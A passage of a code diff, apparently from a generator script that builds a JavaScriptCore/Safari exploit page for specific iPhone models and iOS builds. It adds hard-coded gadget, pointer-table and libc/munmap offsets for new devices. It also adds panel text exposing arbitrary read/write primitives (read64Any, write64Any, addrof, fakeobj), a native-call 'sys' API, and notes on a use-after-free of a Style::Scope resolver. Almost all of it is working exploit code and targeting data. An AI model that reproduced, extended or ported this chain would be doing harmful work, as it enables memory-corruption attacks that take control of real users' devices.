-    if (QSEEN.length) {
-      for (i = 0; i < QSEEN.length; i++) {
-        line(root, "ln m", "  " + QSEEN[i]);
+    if (!DFGENV) {
+      line(root, "sep", "");
+      line(root, "hd", "quiet window \u00b7 parent DOM hidden from " +
+        "/cont/quiesce_pre to this panel");
+      if (QSEEN.length) {
+        for (i = 0; i < QSEEN.length; i++) {
+          line(root, "ln m", "  " + QSEEN[i]);
+        }
+      } else {
+        line(root, "ln m", "  (no /q1 or /q2 report reached the glue: quiet " +
+          "mode off, or ?nc=1 absent)");
       }
-    } else {
-      line(root, "ln m", "  (no /q1 or /q2 report reached the glue: quiet " +
-        "mode off, or ?nc=1 absent)");
+      line(root, "ln", "why blank: ?iso=1 hides <html> right before the aimed " +
+        "free, so no style/layout pass can reach the dangling Style::Scope " +
+        "resolver -- this panel is the first thing painted since " +
+        "(RESEARCH.md §1.7.1)");
     }
-    line(root, "ln", "why blank: ?iso=1 hides <html> right before the aimed " +
-      "free, so no style/layout pass can reach the dangling Style::Scope " +
-      "resolver -- this panel is the first thing painted since " +
-      "(RESEARCH.md §1.7.1)");
 
     /* -- one block per native-call row ----------------------------------- */
     for (i = 0; i < ROWS.length; i++) {
@@ -5284,24 +5493,37 @@ PRE = r"""
     }
 
     /* -- footer: the page is the attach surface, not this panel ---------- */
-    line(root, "fl", "page is live: attach Safari Web Inspector (Settings \u203a " +
-      "Safari \u203a Advanced \u203a Web Inspector, then Develop \u203a this Air " +
-      "\u203a this page) and call the page's own globals: " +
-      "read64Any(addr) write64Any(addr, qword) read64(addr) write64(addr, qword) " +
-      "addrof(obj) fakeobj(cell) window.__fake window.__D " +
-      "window.sys (the interactive native-call API: sys.help() lists the calls; " +
-      "sys.stat64(path)/getcwd()/urandom(n)/access(path)/probe/open/close/read/write) " +
-      "window.__nc.runRow(i) window.__nc.rows. " +
-      "After the landing V.butterfly is Barr again, so runRow(0) (the " +
-      "read-only slot probe) is the safe re-entry: __nc.run() and runRow(i>0) " +
-      "refused until window.__ncUnsafe=true is set by hand, because a second " +
-      "heal would retarget XA-8 and destroy Barr. " +
-      "This panel is a log: nothing here interacts, navigates or reloads.");
+    if (DFGENV) {
+      line(root, "fl", "page is live: attach Safari Web Inspector (Settings \u203a " +
+        "Safari \u203a Advanced \u203a Web Inspector, then Develop \u203a this device " +
+        "\u203a this page) and call the page's own globals: " +
+        "read64Any(addr) write64Any(addr, qword) read64(addr) write64(addr, qword) " +
+        "addrof(obj) fakeobj(cell) " +
+        "window.sys (the interactive native-call API: sys.help() lists the calls; " +
+        "sys.stat64(path)/getcwd()/urandom(n)/access(path)/probe/open/close/read/write) " +
+        "window.__nc.runRow(i) window.__nc.rows. " +
+        "DFG runs are one-shot per page realm; reload for a fresh context. " +
+        "This panel is a log: nothing here interacts, navigates or reloads.");
+    } else {
+      line(root, "fl", "page is live: attach Safari Web Inspector (Settings \u203a " +
+        "Safari \u203a Advanced \u203a Web Inspector, then Develop \u203a this Air " +
+        "\u203a this page) and call the page's own globals: " +
+        "read64Any(addr) write64Any(addr, qword) read64(addr) write64(addr, qword) " +
+        "addrof(obj) fakeobj(cell) window.__fake window.__D " +
+        "window.sys (the interactive native-call API: sys.help() lists the calls; " +
+        "sys.stat64(path)/getcwd()/urandom(n)/access(path)/probe/open/close/read/write) " +
+        "window.__nc.runRow(i) window.__nc.rows. " +
+        "After the landing V.butterfly is Barr again, so runRow(0) (the " +
+        "read-only slot probe) is the safe re-entry: __nc.run() and runRow(i>0) " +
+        "refused until window.__ncUnsafe=true is set by hand, because a second " +
+        "heal would retarget XA-8 and destroy Barr. " +
+        "This panel is a log: nothing here interacts, navigates or reloads.");
+    }
 
     return UI.root;
   }
 
-  arm();
+  if (!DFGENV) arm();
 })();
 """
 
@@ -5343,6 +5565,34 @@ PF_STATIC = {
                        "0x1eba8d820 has low14 0x1820 and S is 16 KiB aligned, "
                        "so static must end 0x1820 (0x1ea09d820 = 24A446-0x10); "
                        "confirmed on device by the _stat64 slot gate"),
+    "A20|24B156": (0x1E37BD2F8,
+                   "MEASURED from the A20 24B156 x1 shared cache extracted "
+                   "from iPhone19,3_27.2.1: the UChars UTextFuncs table at "
+                   "0x1e37bd2f8 (tableSize 0x70; nativeLength +0x18; access "
+                   "+0x20).  On the 27.2.1 device the live pf was "
+                   "0x1ef7412f8, so S=0xbf84000 (16 KiB aligned)"),
+    "A19|24B156": (0x1E331A148,
+                   "MEASURED from the 24B156 regular shared cache (the A19 "
+                   "reference table is the same UChars UTextFuncs layout)"),
+}
+
+# Offsets-table keys that native-call/sys_extras.js has a full per-table
+# slot/target table for (BUILD_TABLES in that file, keyed like TBL.key).
+# Keep in sync with its BUILD_TABLES keys.  A table key absent here stays
+# fail-closed: the glue does not fetch sys_extras at all, because its gates
+# would read unmapped cache addresses at that build's slide and kill
+# WebContent.
+SYS_EXTRAS_TABLES = {
+    "A19 Pro|24A437": 1,
+    "vPhone Guava|24A437": 1,
+    "A19 Pro|24A446": 1,
+    "A19|24A446": 1,
+    "A19|24A437": 1,
+    "A19|24B156": 1,
+    "A20|24A437": 1,
+    "A20|24A446": 1,
+    "A20|24A94425": 1,
+    "A20|24B156": 1,
 }
 
 # RESEARCH.md §1.4.1: the __jsc_ops memory primitives (operationMemoryFill =
@@ -5375,6 +5625,21 @@ JSC_OPS = {
         "dispatch": (0x1E8FDD640, 0x1840A68C0, 0xF9400800B40000E0,
                      0xFFFFFFFFFFFFFFFF),
     },
+    # A20 24B156 (iPhone19,2/19,3/19,7): keyed by table key, not by build,
+    # because A19|24B156 has a different cache layout.  Sources: A20 24B156
+    # JavaScriptCore + CoreGraphics extracted from 24B156__iPhone19,3;
+    # JSC __jsc_ops cells and CoreGraphics noop/dispatch cells
+    # (zombie_DrawRects/filter_DrawRects).  memcopy is 0-mod-8 here,
+    # memfill is 4-mod-8.
+    "A20|24B156": {
+        "invoke":   (0x1E52174B0, 0x1AB8954FC, 0xDAC1A7FE, 0xFFFFFFFF),
+        "memfill":  (0x1E4058CF0, 0x19B25B4CC, 0x153A83A5, 0xFFFFFFFF),
+        "memcopy":  (0x1E4058CE0, 0x19B25B4C8, 0x153A67A6, 0xFFFFFFFF),
+        "noop":     (0x1E223EC58, 0x183D4F8DC, 0xD65F03C052800000,
+                     0xFFFFFFFFFFFFFFFF),
+        "dispatch": (0x1E223EDB0, 0x183EF79D8, 0xF9400800B40000E0,
+                     0xFFFFFFFFFFFFFFFF),
+    },
 }
 
 # RESEARCH.md §1.5.3: _munmap is the libsqlite3 __AUTH import cell already in
@@ -5389,6 +5654,20 @@ JSC_OPS = {
 MUNMAP_OPS = {
     "24A437": (0xA9BE4FF4D503237F, 0xFFFFFFFFFFFFFFFF),
     "24A446": (0xA9BE4FF4D503237F, 0xFFFFFFFFFFFFFFFF),
+    # A20 24B156: libsystem_kernel _munmap prologue at 0x239aed20c+S
+    # (fe a7 c1 da f4 4f be a9); target is 4-mod-8 (rdQ gate).
+    "A20|24B156": (0xA9BE4FF4DAC1A7FE, 0xFFFFFFFFFFFFFFFF),
+}
+
+# D-A dispatcher cells used by sys.munmap / callX05B2.  Keyed by table key
+# first, then build, exactly like JSC_OPS/MUNMAP_OPS (24B156 differs A19 vs A20).
+DA_OPS = {
+    "24A437": (0x1E8FE5FC8, 0x184191238, 0xB40000C8F9400008,
+               0xFFFFFFFFFFFFFFFF),
+    "24A446": (0x1E8FE5FC8, 0x184191238, 0xB40000C8F9400008,
+               0xFFFFFFFFFFFFFFFF),
+    "A20|24B156": (0x1E2250C58, 0x183FDFF04, 0xB40000C8F9400008,
+                   0xFFFFFFFFFFFFFFFF),
 }
 
 
@@ -5456,19 +5735,25 @@ def table_doc(table):
     # RESEARCH.md §1.4.1: the __jsc_ops/invoke cells are a SEPARATE table -- the
     # window.sys slot census (sys.status().slots) is the libc rung set and
     # must not change when a JSC-op cell is added.
-    js = JSC_OPS.get(table.build)
+    js = JSC_OPS.get(table.key) or JSC_OPS.get(table.build)
     if js:
         doc["jsc"] = {name: {"slot": "0x%xn" % r[0],
                              "target": "0x%xn" % r[1],
                              "code": "0x%xn" % r[2],
                              "cmask": "0x%xn" % r[3]}
                       for name, r in sorted(js.items())}
-    mu = MUNMAP_OPS.get(table.build)
+    mu = MUNMAP_OPS.get(table.key) or MUNMAP_OPS.get(table.build)
     if mu and table.has("_munmap") and table.targets.get("_munmap"):
         doc["munmap"] = {"slot": "0x%xn" % table.require("_munmap"),
                          "target": "0x%xn" % table.targets["_munmap"],
                          "code": "0x%xn" % mu[0],
                          "cmask": "0x%xn" % mu[1]}
+    da = DA_OPS.get(table.key) or DA_OPS.get(table.build)
+    if da:
+        doc["da"] = {"slot": "0x%xn" % da[0],
+                     "target": "0x%xn" % da[1],
+                     "code": "0x%xn" % da[2],
+                     "cmask": "0x%xn" % da[3]}
     return doc
 
 
@@ -5491,11 +5776,15 @@ def _js_table(doc):
     mu_s = ("null" if mu is None else
             "{slot: %s, target: %s, code: %s, cmask: %s}" % (
                 mu["slot"], mu["target"], mu["code"], mu["cmask"]))
+    da = doc.get("da")
+    da_s = ("null" if da is None else
+            "{slot: %s, target: %s, code: %s, cmask: %s}" % (
+                da["slot"], da["target"], da["code"], da["cmask"]))
     return ('{key: %s, model: %s, build: %s, stat64: %s, geteuid: %s, pf: %s, '
-            'sys: {%s}, jsc: {%s}, munmap: %s}'
+            'sys: {%s}, jsc: {%s}, munmap: %s, da: %s}'
             % (json.dumps(doc["key"]), json.dumps(doc["model"]),
                json.dumps(doc["build"]), sym(doc["stat64"]),
-               sym(doc["geteuid"]), pfs, sys_rows, jsc_rows, mu_s))
+               sym(doc["geteuid"]), pfs, sys_rows, jsc_rows, mu_s, da_s))
 
 
 def build_rows(table, run="nc"):
@@ -5971,6 +6260,7 @@ def render(table, src_note=""):
                           for t, js in seq) + "]"
     harness = emit.HARNESS
     out = PRE.replace("__TBL__", _js_table(table_doc(table)))
+    out = out.replace("__SYS_EXTRAS_TABLES__", json.dumps(SYS_EXTRAS_TABLES))
     out = out.replace("__ROWS__", body)
     out = out.replace("__META__", json.dumps(build_meta(seq)))
     out = out.replace("__HARNESS__", harness)
